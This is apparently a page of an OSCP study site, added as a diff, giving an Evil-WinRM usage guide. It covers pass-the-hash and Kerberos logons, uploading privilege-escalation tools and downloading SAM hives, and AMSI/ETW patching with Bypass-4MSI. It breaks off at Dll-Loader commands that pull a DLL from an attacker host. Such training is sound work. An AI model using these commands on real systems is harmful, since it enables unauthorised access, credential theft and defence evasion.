@@ -1,0 +1,374 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8"><meta content="width=device-width,initial-scale=1" name="viewport">
+<title>Evil-WinRM Guide</title>
+<meta content="Evil-WinRM for OSCP: version check, password, hash, Kerberos and certificate logons, upload and download, script and .NET loading, Bypass-4MSI boundary, use cases and failure routing." name="description">
+<link href="style.css" rel="stylesheet"><link href="layout.css" rel="stylesheet">
+<link href="data:image/svg+xml,%3Csvg%20xmlns=%27http://www.w3.org/2000/svg%27%20viewBox=%270%200%2064%2064%27%3E%3Crect%20width=%2764%27%20height=%2764%27%20rx=%2712%27%20fill=%27%23121318%27/%3E%3Cpath%20d=%27M15%2020l14%2012-14%2012M34%2045h15%27%20fill=%27none%27%20stroke=%27%23a49ab8%27%20stroke-width=%276%27%20stroke-linecap=%27round%27%20stroke-linejoin=%27round%27/%3E%3C/svg%3E" rel="icon">
+<noscript><style>.back-top{position:static;display:block;width:max-content;margin:1rem}.site-header{position:relative}.masthead{display:flex;flex-wrap:wrap;align-items:center}.masthead .brand{flex:0 1 auto;min-width:0}.site-directory{flex:0 1 auto;min-width:0;max-width:100%}.site-directory[open]{flex:0 0 100%}.site-directory[open]>summary{width:max-content;max-width:100%}.site-directory .directory-grid{position:static;width:100%;max-height:none;overflow:visible}.search-launch,.jump-toolbar,.topic-filter-label,#topic-filter,.rx-search,.rx-chips,.rx-evidence,.copy,.mode-switch,.controls,.picker-controls,.filterbar,.transfer-picker,.transfer-search,.bar{display:none!important}.site-directory{display:block!important}</style></noscript>
+</head>
+<body>
+<a class="skip-link" href="#main-content">Skip to content</a>
+<header class="site-header"><div class="masthead"><a class="brand" href="index.html"><b>offsec</b> / reference</a><nav class="site-groups" aria-label="Main categories"><a class="exam-tab" href="exam.html">Exam</a><a href="quick-cards.html">Cards</a><a href="enumeration.html#first-pass">Recon</a><a href="web-card.html#first">Web</a><a aria-current="true" href="lpe-card.html">Host</a><a href="ad-creds-card.html#start">AD</a><a href="foundations.html">Study</a><a href="cloud-containers.html">Platforms</a></nav><button class="search-launch" type="button" data-open-search>Search <kbd>Ctrl K</kbd></button><details class="site-directory"><summary>All pages</summary><nav class="directory-grid" aria-label="All pages and shortcuts"><div class="directory-home"><b>Home</b><a href="index.html">Offensive security reference</a></div><div><b>Exam</b><a href="exam.html">Exam card</a><a href="cheatsheet.html">Checklist</a><a href="stuck-notes.html">Stuck notes</a><a href="tracker.html">Tracker</a><a href="reporting.html">Reporting</a><a href="report-builder.html">Report builder</a><a href="reports.html">Example reports</a><a href="exam-tool-rules.html">Tool rules</a><a href="assessment.html">Assessment &amp; retest</a><a href="workflows.html">Next step &amp; fallback</a><a href="field-reporting.html">Evidence &amp; submission</a><a href="field-fallbacks.html">Exam-day fallbacks</a><a href="field-reporting-checklist.html">Reporting checklist</a></div><div><b>Quick cards</b><a href="quick-cards.html">Choose a task</a><a href="web-card.html">Web foothold</a><a href="shell-card.html">Shell and terminal</a><a href="transfer-card.html">File transfer</a><a href="lpe-card.html">Privilege escalation</a><a href="ad-creds-card.html">AD credentials</a><a href="host-creds-card.html">Standalone credentials</a><a href="access-card.html">Credential access</a><a href="creds-card.html">Credential sources</a><a href="scripts-card.html">Run or adapt a script</a><a href="powershell-card.html">PowerShell scripts</a><a href="database-card.html">Database session</a><a href="pivot-card.html">Pivot and route</a></div><div><b>Enumerate</b><a href="enumeration.html">Enumeration</a><a href="services.html">Services</a><a href="output.html">Tool output</a><a href="recognize.html">Recognize → Verify</a><a href="field-autorecon.html">AutoRecon guide</a></div><div><b>Web</b><a href="web.html">Web decisions</a><a href="web-manual.html">Manual workbench</a><a href="browser-security.html">Browser &amp; federation</a></div><div><b>Exploit</b><a href="tools.html">Command hub</a><a href="chains.html">Chaining</a><a href="transfers.html">File movement</a><a href="privesc.html">Privilege escalation</a><a href="penelope.html">Penelope guide</a><a href="evil-winrm.html" aria-current="page">Evil-WinRM</a><a href="tool-sources.html">Tool sources &amp; build</a><a href="credentials.html">Credentials</a><a href="pivoting.html">Pivoting</a><a href="credential-workflows.html">Credential tasks</a><a href="script-workflows.html">Script tasks</a><a href="dll-hijack-workflow.html">DLL hijacking</a></div><div><b>AD</b><a href="ad.html">Active Directory</a><a href="nxc-modules.html">NetExec modules</a><a href="kerberos-workflows.html">Kerberos tickets</a><a href="identity-workflows.html">Identity workflows</a><a href="field-bloodhound.html">BloodHound guide</a></div><div><b>Study</b><a href="foundations.html">Foundations</a><a href="study.html">PEN-200 study</a><a href="advanced.html">Specialist labs</a><a href="htb.html">HTB workflow</a><a href="references.html">References</a><a href="oscp-crosswalk.html">OSCP coverage check</a><a href="recognition-static.html">Static recognition catalog</a><a href="checklist-static.html">Static checklist</a></div><div><b>Platforms</b><a href="cloud-containers.html">Cloud &amp; containers</a><a href="source-ci.html">Source &amp; CI/CD</a><a href="platforms.html">Hosts, networks &amp; devices</a><a href="binary-forensics.html">Binary, forensics &amp; crypto</a></div><div class="directory-shortcuts"><b>Direct section shortcuts</b><a href="oscp-function-compatibility.html?study=pen200">OSCP tool function audit</a><a href="reporting.html#nav-qa">Report final QA</a><a href="study.html#nav-scanning">Vulnerability-scanning theory</a><a href="privesc.html#linux-privilege-escalation-manual-fallback">Manual Linux privilege escalation</a><a href="privesc.html#windows-privilege-escalation-manual-fallback">Manual Windows privilege escalation</a><a href="tools.html#shells-and-transfer-writable-directories">Writable-directory checks</a><a href="privesc.html#windows-privilege-escalation-mimikatz">Mimikatz</a><a href="tools.html#operator-qol">Terminal and file helpers</a><a href="enumeration.html#niche">Niche enumeration</a><a href="web-manual.html#stuck">Manual web: stuck protocol</a><a href="nxc-modules.html#nav-lsassy-under-pressure">lsassy troubleshooting</a><a href="output.html#reading-contract">How to interpret tool output</a><a href="identity-workflows.html#adcs-taxonomy">Certificate taxonomy</a><a href="oscp-crosswalk.html#bok-map">Current public OSCP crosswalk</a><a href="credential-workflows.html#ad-credential-flow">AD credential route</a><a href="credential-workflows.html#standalone-credential-flow">Standalone credential route</a><a href="script-workflows.html#run-enumerator">Run one enumerator</a><a href="transfer-card.html#verify">Verify a transferred file</a><a href="database-card.html#context">Database identity and capability</a></div><div class="directory-added"><b>Build &amp; research</b><a href="poc-build-hub.html">PoC build &amp; repair</a><a href="kali-cpp-poc-card.html">Kali C/C++ PoC build</a><a href="exploit-research.html">Exploit research</a></div><div class="directory-improvements"><b>Exam &amp; recovery</b><a href="diagnostic-hub.html">Error-first diagnostics</a><a href="oscp-command-quickcheck.html">OSCP command labels</a><a href="tool-readiness.html">Local tool preflight</a><a href="offline-use.html">Offline reference</a></div><div class="directory-privileges"><b>Windows token rights</b><a href="whoami-priv-card.html">whoami /priv quick triage</a><a href="windows-privilege-baselines.html">All 36 privileges</a><a href="runascs-reference.html">RunasCs execution</a><a href="windows-token-effective-access.html">Token and effective access</a><a href="gpo-control-workflow.html">GPO control workflow</a><a href="runascs-failure-matrix.html">RunasCs failure analysis</a><a href="oscp-workflow-eligibility.html">OSCP workflow eligibility</a><a href="windows-privilege-playbooks.html">Eight privilege playbooks</a></div><div class="directory-privilege-playbooks"><b>Privilege playbooks</b><a href="windows-privilege-playbooks.html">Eight privilege routes</a><a href="windows-token-context.html">Token and access context</a><a href="gpo-control-impact.html">GPO impact</a><a href="windows-privilege-failures.html">Failure diagnosis</a></div><div class="directory-local-labs"><b>Local services and labs</b><a href="local-service-access.html">Native clients and local services</a></div></nav></details></div><nav class="page-tabs" aria-label="Exploit pages"><a href="evil-winrm.html" aria-current="page">Evil-WinRM</a><a href="ad.html">Active Directory</a><a href="credentials.html">Credentials</a><a href="pivoting.html">Pivoting</a></nav></header>
+<noscript><div class="wrap script-fallback"><strong>JavaScript is disabled.</strong> Read with All pages, topic links and browser Find. <a href="recognition-static.html">Static recognition catalog</a> · <a href="checklist-static.html">Static checklist</a> · <a href="workflows.html#manual-journal">Manual tracker</a>. Saved OSCP filters and progress do not apply.</div></noscript>
+<main class="wrap" data-collapse="h2" id="main-content" tabindex="-1">
+<h1>Evil-WinRM guide</h1>
+<p class="lede">Evil-WinRM gives you an interactive PowerShell session over WinRM (5985/5986) from a password, an NT hash, a Kerberos ticket or a client certificate. Most of the time you only need three things from it: a shell, <code>upload</code> and <code>download</code>. Script loading, in-memory .NET execution and <code>Bypass-4MSI</code> are optional extras. Each one changes what runs on the target, so decide on them deliberately.</p>
+<p class="chain-link"><strong>Not sure WinRM will accept the credential?</strong> Test it first with <a href="nxc-modules.html#proto-winrm">NetExec's WinRM protocol</a>. <code>(Pwn3d!)</code> there means you can open a WinRM shell. It does not mean you are a local administrator.</p>
+<div class="hero-meta"><span class="tag core">VALIDATE WITH NXC</span><span class="tag manual">UPLOAD / DOWNLOAD</span><span class="tag care">LOADERS NEED BYPASS-4MSI</span></div>
+<div class="callout danger"><strong>OSCP boundary:</strong> Evil-WinRM is a remote-shell client, so using it doesn't count as automatic exploitation. Two menu features act on the target process, though. <code>Bypass-4MSI</code> patches AMSI and ETW inside your session's PowerShell host. <code>Donut-Loader</code> injects shellcode into another process. Since v3.7, <code>Invoke-Binary</code>, <code>Dll-Loader</code> and <code>Donut-Loader</code> only load after <code>Bypass-4MSI</code> has run. A typical OSCP path needs none of them: upload the file and run it from disk instead. A Meterpreter payload loaded through Donut is still Metasploit, so it counts as your one Metasploit target.</div>
+<div class="jump-toolbar" data-layout-ui=""><label for="section-jump">On this page</label><select id="section-jump"><option value="">Jump to a section…</option><option value="ewr-need">What do you need?</option><option value="ewr-build">Install and version check START HERE</option><option value="ewr-precheck">Before you connect</option><option value="ewr-auth">Authenticate</option><option value="ewr-session">Inside the session</option><option value="ewr-transfer">Upload and download</option><option value="ewr-scripts">Load PowerShell scripts -s</option><option value="ewr-exes">Run .NET assemblies -e</option><option value="ewr-amsi">Bypass-4MSI DECIDE FIRST</option><option value="ewr-usecases">Use cases</option><option value="ewr-alternatives">Other WinRM clients</option><option value="ewr-failure">Failure router</option><option value="ewr-sources">Primary sources</option></select><button class="topics-toggle" type="button" aria-controls="topic-directory" aria-expanded="false">Topics</button></div><details class="topic-directory" data-layout-ui="" id="topic-directory"><summary>Browse every topic on this page <span>30</span></summary><label class="topic-filter-label" for="topic-filter">Filter topic titles</label><input id="topic-filter" type="search" placeholder="Find a subsection…"><nav aria-label="All topics on this page"><ul class="topic-list"><li class="topic-major"><a href="#ewr-need">What do you need?</a></li><li class="topic-major"><a href="#ewr-build">Install and version check START HERE</a></li><li class="topic-minor"><a href="#ewr-build-detect">Detect the build</a></li><li class="topic-minor"><a href="#ewr-build-diff">Version differences that change commands</a></li><li class="topic-major"><a href="#ewr-precheck">Before you connect</a></li><li class="topic-major"><a href="#ewr-auth">Authenticate</a></li><li class="topic-minor"><a href="#ewr-auth-password">Password</a></li><li class="topic-minor"><a href="#ewr-auth-hash">NT hash (pass-the-hash)</a></li><li class="topic-minor"><a href="#ewr-auth-kerberos">Kerberos ticket</a></li><li class="topic-minor"><a href="#ewr-auth-cert">Client certificate</a></li><li class="topic-minor"><a href="#ewr-auth-transport">SSL, port, URL and user agent</a></li><li class="topic-major"><a href="#ewr-session">Inside the session</a></li><li class="topic-minor"><a href="#ewr-session-builtins">Built-in commands</a></li><li class="topic-minor"><a href="#ewr-session-limits">What the shell can't do</a></li><li class="topic-major"><a href="#ewr-transfer">Upload and download</a></li><li class="topic-major"><a href="#ewr-scripts">Load PowerShell scripts -s</a></li><li class="topic-major"><a href="#ewr-exes">Run .NET assemblies -e</a></li><li class="topic-minor"><a href="#ewr-exes-invoke">Invoke-Binary</a></li><li class="topic-minor"><a href="#ewr-exes-dll">Dll-Loader and Donut-Loader</a></li><li class="topic-major"><a href="#ewr-amsi">Bypass-4MSI DECIDE FIRST</a></li><li class="topic-major"><a href="#ewr-usecases">Use cases</a></li><li class="topic-minor"><a href="#ewr-usecase-privesc">Privilege-escalation pass</a></li><li class="topic-minor"><a href="#ewr-usecase-backup">SeBackupPrivilege → SAM/SYSTEM or NTDS</a></li><li class="topic-minor"><a href="#ewr-usecase-loot">Credential and file loot</a></li><li class="topic-minor"><a href="#ewr-usecase-ad">AD enumeration from the session</a></li><li class="topic-minor"><a href="#ewr-usecase-revshell">Hand off to a reverse shell</a></li><li class="topic-minor"><a href="#ewr-usecase-proof">Proof and evidence</a></li><li class="topic-major"><a href="#ewr-alternatives">Other WinRM clients</a></li><li class="topic-major"><a href="#ewr-failure">Failure router</a></li><li class="topic-major"><a href="#ewr-sources">Primary sources</a></li></ul><p class="topic-empty" hidden>No matching topic.</p></nav></details>
+
+
+<h2 id="ewr-need">What do you need?</h2>
+<div role="group" aria-label="Choose an Evil-WinRM need" class="state-grid">
+<a class="state-card urgent" href="#ewr-precheck"><b>WinRM port is open</b><span>Prove the credential works with nxc before you connect.</span></a>
+<a class="state-card" href="#ewr-auth"><b>Have a password or hash</b><span><code>-p</code>, <code>-H</code>, or no <code>-p</code> to be prompted.</span></a>
+<a class="state-card" href="#ewr-auth-kerberos"><b>Kerberos only / NTLM blocked</b><span>Ticket, FQDN, realm, <code>-K</code>.</span></a>
+<a class="state-card" href="#ewr-transfer"><b>Move a file</b><span><code>upload</code> / <code>download</code>, with wildcards.</span></a>
+<a class="state-card" href="#ewr-usecases"><b>Shell landed, now what?</b><span>Privesc checks, privileges, loot, AD.</span></a>
+<a class="state-card" href="#ewr-failure"><b>Connection or command failed</b><span>Route by error class.</span></a>
+</div>
+<div class="table-wrap"><table class="matrix"><caption class="visually-hidden">Evil-WinRM quick map</caption><thead><tr><th>Need</th><th>Command</th><th>Notes</th></tr></thead><tbody>
+<tr><td>Password shell</td><td><code>evil-winrm -i "$IP" -u "$U" -p "$P"</code></td><td>Leave out <code>-p</code> and it prompts, so the password stays out of shell history.</td></tr>
+<tr><td>Pass-the-hash</td><td><code>evil-winrm -i "$IP" -u "$U" -H "$NTHASH"</code></td><td>32 hex characters, NT half only. Can't be combined with <code>-p</code>.</td></tr>
+<tr><td>HTTPS listener</td><td><code>evil-winrm -i "$IP" -u "$U" -p "$P" -S</code></td><td><code>-S</code> switches the port to 5986. Put any <code>-P</code> <em>after</em> <code>-S</code>.</td></tr>
+<tr><td>Kerberos ticket</td><td><code>evil-winrm -i dc01.dom.local -r DOM.LOCAL</code></td><td>Uses <code>KRB5CCNAME</code>, or <code>-K FILE</code> on 3.8+. Needs the FQDN and a krb5 realm.</td></tr>
+<tr><td>Client certificate</td><td><code>evil-winrm -i "$IP" -S -c cert.pem -k key.pem</code></td><td>Only works on an HTTPS listener with certificate mapping configured.</td></tr>
+<tr><td>Session log</td><td>add <code>-l</code></td><td>Writes to <code>~/evil-winrm-logs/</code>. Good for evidence.</td></tr>
+<tr><td>Kali → target</td><td><code>upload $TOOLS/winpeas-x64.exe winPEASx64.exe</code></td><td>Lands in the remote current directory unless you give a destination.</td></tr>
+<tr><td>Target → Kali</td><td><code>download C:\Windows\Temp\sam.save sam.save</code></td><td>Saved to Kali's current directory by default.</td></tr>
+</tbody></table></div>
+
+<h2 id="ewr-build">Install and version check <span class="tag core">START HERE</span></h2>
+<div class="stack">
+<div class="panel">
+<h3 id="ewr-build-detect">Detect the build</h3>
+<p class="command-context">Kali · Bash · before the exam</p>
+<pre data-copy-shell="bash"><button class="copy" type="button">copy</button><code>sudo apt install evil-winrm         # or: gem install evil-winrm
+evil-winrm -V
+evil-winrm -h | grep -c -- '--ccache'   # 1 = ticket-file support (3.8+)
+sudo apt install krb5-user              # only needed for Kerberos auth
+mkdir -p $TOOLS/{ps1,exe}              # folders for -s and -e</code></pre>
+<p class="note">Run <code>evil-winrm -h</code> once on exam day. The option list is short, and which flags exist tells you the version faster than the changelog does.</p>
+</div>
+<div class="panel">
+<h3 id="ewr-build-diff">Version differences that change commands</h3>
+<div class="table-wrap"><table class="matrix"><caption class="visually-hidden">Evil-WinRM version differences</caption><thead><tr><th>Version</th><th>Change you will notice</th></tr></thead><tbody>
+<tr><td>3.0</td><td><code>-l</code> session logging; remote path tab-completion (turn it off with <code>-N</code>).</td></tr>
+<tr><td>3.5</td><td>Wildcards in <code>upload</code> / <code>download</code>.</td></tr>
+<tr><td>3.6</td><td><code>-a</code> user agent; ETW patch added to <code>Bypass-4MSI</code>.</td></tr>
+<tr><td>3.7</td><td><code>menu</code> loads <code>Invoke-Binary</code>, <code>Dll-Loader</code> and <code>Donut-Loader</code> <strong>only after</strong> <code>Bypass-4MSI</code>.</td></tr>
+<tr><td>3.8</td><td><code>-K</code> ticket file (ccache or kirbi); per-host history in <code>~/.evil-winrm/history/</code>; <code>clear</code> / <code>cls</code>; Kerberos over SSL fixed.</td></tr>
+<tr><td>4.1</td><td><code>quit</code> and Ctrl-D exit; keepalive against idle disconnects; <code>download</code> path-traversal fix; no more false "connected" prompt when the handshake fails.</td></tr>
+</tbody></table></div>
+</div>
+</div>
+
+<h2 id="ewr-precheck">Before you connect</h2>
+<p class="command-context">Kali · Bash</p>
+<pre data-copy-shell="bash"><button class="copy" type="button">copy</button><code>nmap -Pn -p5985,5986 -sV "$IP"
+nxc winrm "$IP" -u "$U" -p "$P"               # (Pwn3d!) = WinRM shell allowed
+nxc winrm "$IP" -u "$U" -H "$NTHASH"
+nxc winrm "$IP" -u "$U" -p "$P" --local-auth  # local account, not domain
+nxc winrm "$RANGE" -u "$U" -p "$P" --continue-on-success   # where else?</code></pre>
+<div class="table-wrap"><table class="matrix"><caption class="visually-hidden">Who can open a WinRM shell</caption><thead><tr><th>Account</th><th>Usually gets a shell?</th><th>Why</th></tr></thead><tbody>
+<tr><td>Member of <em>Remote Management Users</em></td><td>Yes</td><td>That group exists to grant WinRM access. Look for it in BloodHound as <code>CanPSRemote</code>.</td></tr>
+<tr><td>Domain account in local <em>Administrators</em></td><td>Yes</td><td>Remote UAC doesn't filter domain accounts.</td></tr>
+<tr><td>Built-in local Administrator (RID 500)</td><td>Yes</td><td>Exempt from remote UAC filtering by default.</td></tr>
+<tr><td>Other local admin accounts</td><td>Often no</td><td>Remote UAC filters the token unless <code>LocalAccountTokenFilterPolicy=1</code>.</td></tr>
+<tr><td>Plain domain user</td><td>No</td><td>Valid credentials, no WinRM right. Evil-WinRM reports this as <code>WinRMAuthorizationError</code>.</td></tr>
+</tbody></table></div>
+
+<h2 id="ewr-auth">Authenticate</h2>
+<div class="stack">
+<div class="panel">
+<h3 id="ewr-auth-password">Password</h3>
+<p class="command-context">Kali · Bash</p>
+<pre data-copy-shell="bash"><button class="copy" type="button">copy</button><code>evil-winrm -i "$IP" -u "$U" -p "$P"
+evil-winrm -i "$IP" -u "$U"                     # prompts, keeps it out of history
+evil-winrm -i "$IP" -u "$DOMAIN\\$U" -p "$P"    # explicit domain account
+evil-winrm -i "$IP" -u "$U" -p "$P" -l          # log the session
+evil-winrm -i "$IP" -u "$U" -p "$P" -s $TOOLS/ps1/ -e $TOOLS/exe/</code></pre>
+<p class="note">Quote passwords that contain <code>$</code>, <code>!</code> or spaces. For IPv6, add the address to <code>/etc/hosts</code> and pass the hostname to <code>-i</code>.</p>
+</div>
+<div class="panel">
+<h3 id="ewr-auth-hash">NT hash (pass-the-hash)</h3>
+<p class="command-context">Kali · Bash</p>
+<pre data-copy-shell="bash"><button class="copy" type="button">copy</button><code>evil-winrm -i "$IP" -u Administrator -H "$NTHASH"
+# secretsdump/nxc print LM:NT — keep only the 32 characters after the colon
+echo 'aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c089c0' | cut -d: -f2</code></pre>
+<p class="note">The format check is strict: anything other than 32 hex characters fails with <em>Invalid hash format</em>. A hash only works where NTLM is accepted. If NTLM is disabled, turn the hash into a ticket (<code>impacket-getTGT -hashes :$NTHASH</code>) and use Kerberos.</p>
+</div>
+</div>
+<div class="stack">
+<div class="panel">
+<h3 id="ewr-auth-kerberos">Kerberos ticket</h3>
+<p class="command-context">Kali · Bash</p>
+<pre data-copy-shell="bash"><button class="copy" type="button">copy</button><code># 1 · Name resolution and realm config (or edit /etc/hosts and /etc/krb5.conf by hand)
+nxc smb "$DC" --generate-hosts-file hosts &amp;&amp; sudo tee -a /etc/hosts &lt; hosts
+nxc smb "$DC" --generate-krb5-file krb5.conf &amp;&amp; export KRB5_CONFIG="$PWD/krb5.conf"
+sudo ntpdate "$DC"                    # clock skew breaks Kerberos (or rdate -n)
+
+# 2 · Get a ticket (password, hash or AES key)
+impacket-getTGT "dom.local/$U:$P" -dc-ip "$DC"
+impacket-getTGT "dom.local/$U" -hashes ":$NTHASH" -dc-ip "$DC"
+export KRB5CCNAME="$PWD/$U.ccache" &amp;&amp; klist
+
+# 3 · Connect with the FQDN, realm in UPPERCASE
+evil-winrm -i dc01.dom.local -r DOM.LOCAL
+evil-winrm -i dc01.dom.local -r DOM.LOCAL -K "$U.ccache"   # 3.8+: ccache or kirbi
+evil-winrm -i web01.dom.local -r DOM.LOCAL --spn HTTP       # SPN prefix if not HTTP</code></pre>
+<p class="note">With <code>-r</code>, Evil-WinRM ignores <code>-u</code> and <code>-p</code> and uses the ticket. <code>-K</code> requires <code>-r</code>. A kirbi file from Rubeus or Mimikatz is converted automatically if <code>impacket-ticketConverter</code> is installed. If you pass an IP, 4.1 offers a reverse DNS lookup, but an FQDN from <code>/etc/hosts</code> is more reliable.</p>
+</div>
+<div class="panel">
+<h3 id="ewr-auth-cert">Client certificate</h3>
+<p class="command-context">Kali · Bash</p>
+<pre data-copy-shell="bash"><button class="copy" type="button">copy</button><code># PFX from AD CS / certipy → separate PEM cert and key
+certipy-ad cert -pfx user.pfx -nokey -out cert.pem
+certipy-ad cert -pfx user.pfx -nocert -out key.pem
+# or: openssl pkcs12 -in user.pfx -clcerts -nokeys -out cert.pem
+#     openssl pkcs12 -in user.pfx -nocerts -nodes -out key.pem
+evil-winrm -i "$IP" -S -c cert.pem -k key.pem</code></pre>
+<p class="note">Certificate logon to WinRM requires an HTTPS listener with certificate mapping configured, which is rare. With an AD CS certificate, the usual route is <code>certipy auth -pfx user.pfx</code> to get the NT hash, then <code>-H</code> or Kerberos (<a href="identity-workflows.html#adcs-taxonomy">certificate taxonomy</a>).</p>
+</div>
+</div>
+<div class="panel">
+<h3 id="ewr-auth-transport">SSL, port, URL and user agent</h3>
+<p class="command-context">Kali · Bash</p>
+<pre data-copy-shell="bash"><button class="copy" type="button">copy</button><code>evil-winrm -i "$IP" -u "$U" -p "$P" -S                 # HTTPS on 5986
+evil-winrm -i "$IP" -u "$U" -p "$P" -S -P 443          # -P after -S, or -S resets it
+evil-winrm -i "$IP" -u "$U" -p "$P" -P 8080 -U /wsman  # non-default HTTP endpoint
+evil-winrm -i "$IP" -u "$U" -p "$P" -n -N              # no colours, no remote completion</code></pre>
+<p class="note">Arguments are processed left to right, so <code>-P 443 -S</code> ends up on 5986. Evil-WinRM doesn't verify the server certificate. <code>-a</code> changes the HTTP user agent, which only matters if a proxy or WAF filters on it.</p>
+</div>
+
+<h2 id="ewr-session">Inside the session</h2>
+<div class="stack">
+<div class="panel">
+<h3 id="ewr-session-builtins">Built-in commands</h3>
+<div class="table-wrap"><table class="matrix"><caption class="visually-hidden">Evil-WinRM built-in commands</caption><thead><tr><th>Command</th><th>What it does</th><th>Needs</th></tr></thead><tbody>
+<tr><td><code>upload SRC [DEST]</code></td><td>Kali file → target, with a progress bar. Wildcards create the destination folder.</td><td>Write access to the destination.</td></tr>
+<tr><td><code>download SRC [DEST]</code></td><td>Target file or folder → Kali. Relative paths resolve from the remote current directory.</td><td>Read access to the source.</td></tr>
+<tr><td><code>services</code></td><td>Lists non-system services with their image path and whether you can query them.</td><td>No admin rights. Good for finding unquoted paths and writable binaries.</td></tr>
+<tr><td><code>menu</code></td><td>Lists functions loaded from <code>-s</code> scripts. After <code>Bypass-4MSI</code>, it also loads the loaders.</td><td><code>-s</code> for scripts.</td></tr>
+<tr><td><code>SCRIPT.ps1</code></td><td>Typing a script's file name from the <code>-s</code> folder loads it into memory with IEX.</td><td><code>-s</code>; AMSI can block it.</td></tr>
+<tr><td><code>Bypass-4MSI</code></td><td>Patches AMSI and ETW in the session process. Waits about 20 seconds after connect.</td><td>See <a href="#ewr-amsi">the boundary</a>.</td></tr>
+<tr><td><code>Invoke-Binary</code></td><td>Runs a .NET assembly from Kali in memory and prints its output when it finishes.</td><td>3.7+: <code>Bypass-4MSI</code>, then <code>menu</code>.</td></tr>
+<tr><td><code>Dll-Loader</code></td><td>Loads a .NET DLL from SMB, HTTP or local disk with <code>Assembly.Load</code>.</td><td>As above.</td></tr>
+<tr><td><code>Donut-Loader</code></td><td>Injects Donut shellcode into a PID.</td><td>As above. <span class="tag ban">LEAVE OFF</span></td></tr>
+<tr><td><code>clear</code> / <code>cls</code> / Ctrl-L</td><td>Clears the screen.</td><td>3.8+</td></tr>
+<tr><td><code>exit</code> / <code>quit</code> / Ctrl-D</td><td>Closes the session. Ctrl-C asks before it exits.</td><td><code>quit</code> and Ctrl-D on 4.1</td></tr>
+</tbody></table></div>
+</div>
+<div class="panel">
+<h3 id="ewr-session-limits">What the shell can't do</h3>
+<ul>
+<li><strong>No interactive programs.</strong> Commands that wait for input (<code>runas</code>, password prompts, a nested <code>powershell</code>, <code>ftp</code>, <code>mimikatz</code> without <code>"exit"</code>) hang the prompt. Pass every argument on the command line, or catch a <a href="#ewr-usecase-revshell">reverse shell</a>.</li>
+<li><strong>Double hop.</strong> A network logon doesn't carry reusable credentials, so <code>dir \\otherhost\share</code>, PowerView against the DC and SharpHound collection can fail with <em>Access denied</em>. Pass credentials explicitly (<code>-Credential</code>, <code>--ldapusername</code>) or run the query from Kali.</li>
+<li><strong>Output arrives when the command finishes.</strong> Long scans look frozen. Run them as a background job, or write to a file and <code>download</code> it.</li>
+<li><strong>It's PowerShell, not CMD.</strong> Use <code>cmd /c "..."</code> for CMD syntax. Check the <em>language mode</em> before you load scripts.</li>
+</ul>
+<p class="command-context">Evil-WinRM prompt</p>
+<pre><button class="copy" type="button">copy</button><code>$ExecutionContext.SessionState.LanguageMode   # FullLanguage vs ConstrainedLanguage
+whoami /all
+Start-Job { C:\Windows\Temp\winPEASx64.exe quiet &gt; C:\Windows\Temp\wp.txt }
+Get-Job; Receive-Job -Id 1</code></pre>
+</div>
+</div>
+
+<h2 id="ewr-transfer">Upload and download</h2>
+<p class="command-context">Evil-WinRM prompt</p>
+<pre><button class="copy" type="button">copy</button><code>cd C:\Windows\Temp                                   # stage somewhere writable
+upload $TOOLS/winpeas-x64.exe winPEASx64.exe               # → C:\Windows\Temp\winPEASx64.exe
+upload $TOOLS/nc.exe C:\Windows\Temp\nc.exe
+upload "~/my tools/Rubeus.exe" Rubeus.exe   # quote paths with spaces
+upload $TOOLS/*.ps1                        # wildcard (3.5+)
+download C:\Windows\Temp\sam.save sam.save          # → Kali current directory
+download C:\Users\svc\Documents\backup.zip ~/loot/backup.zip
+download C:\inetpub\wwwroot\web.config
+download C:\Users\svc\Desktop\*.txt                  # wildcard</code></pre>
+<div class="callout"><strong>Paths:</strong> use absolute local paths to be safe. Older builds rejected relative paths, and in 4.1 they resolve from the directory you started <code>evil-winrm</code> in. Remote destinations default to the prompt's current directory. Docker builds can only see local files under <code>/data</code>. Transfers go base64 over SOAP, so they're slow. For big files, use the <a href="transfers.html#nav-authenticated-smb-share">authenticated SMB share</a>.</div>
+
+<h2 id="ewr-scripts">Load PowerShell scripts <code>-s</code></h2>
+<p class="command-context">Kali · Bash, then Evil-WinRM prompt</p>
+<pre data-copy-kind="mixed"><button class="copy" type="button">copy</button><code># Kali: stage scripts, then connect with -s
+cp /usr/share/windows-resources/powersploit/Recon/PowerView.ps1 $TOOLS/ps1/
+cp /usr/share/windows-resources/powersploit/Privesc/PowerUp.ps1 $TOOLS/ps1/
+evil-winrm -i "$IP" -u "$U" -p "$P" -s $TOOLS/ps1/
+
+# Evil-WinRM prompt: type the file name (Tab completes it), then menu
+PowerUp.ps1
+menu
+Invoke-AllChecks
+PowerView.ps1
+Get-DomainUser -SPN | Select-Object samaccountname,serviceprincipalname</code></pre>
+<p class="note">The script is read from Kali, sent in base64 chunks and run with IEX, so nothing is written to the target's disk. AMSI still scans it, and Defender blocks PowerView/PowerUp with <em>ScriptContainedMaliciousContent</em>. In that case, either <code>upload</code> the script and dot-source it from disk, or decide whether <a href="#ewr-amsi"><code>Bypass-4MSI</code></a> is justified. Only <code>.ps1</code>, <code>.psm1</code> and <code>.psd1</code> files in the <code>-s</code> folder load this way, and spaces in the name break the lookup.</p>
+
+<h2 id="ewr-exes">Run .NET assemblies <code>-e</code></h2>
+<div class="stack">
+<div class="panel">
+<h3 id="ewr-exes-invoke">Invoke-Binary</h3>
+<p class="command-context">Evil-WinRM prompt · session started with <code>-e $TOOLS/exe/</code></p>
+<pre><button class="copy" type="button">copy</button><code>Bypass-4MSI                    # 3.7+: required before menu loads the loaders
+menu
+Invoke-Binary $TOOLS/exe/Seatbelt.exe '-group=user'
+Invoke-Binary $TOOLS/exe/Rubeus.exe 'triage'
+Invoke-Binary $TOOLS/exe/Rubeus.exe 'kerberoast, /nowrap'   # comma = new argv</code></pre>
+<p class="note">This only works for .NET assemblies (it uses <code>Assembly.Load</code>). Native binaries such as <code>nc.exe</code> or <code>PrintSpoofer64.exe</code> fail, so upload and run those instead. Put all arguments in one quoted string, separated by commas. Output appears only after the assembly exits. The path is local to Kali. <code>-e</code> only adds tab completion.</p>
+</div>
+<div class="panel">
+<h3 id="ewr-exes-dll">Dll-Loader and Donut-Loader</h3>
+<p class="command-context">Evil-WinRM prompt · after <code>Bypass-4MSI</code> and <code>menu</code></p>
+<pre><button class="copy" type="button">copy</button><code>Dll-Loader -http -path http://$LHOST/SharpSploit.dll
+Dll-Loader -smb -path \\$LHOST\share\SharpSploit.dll
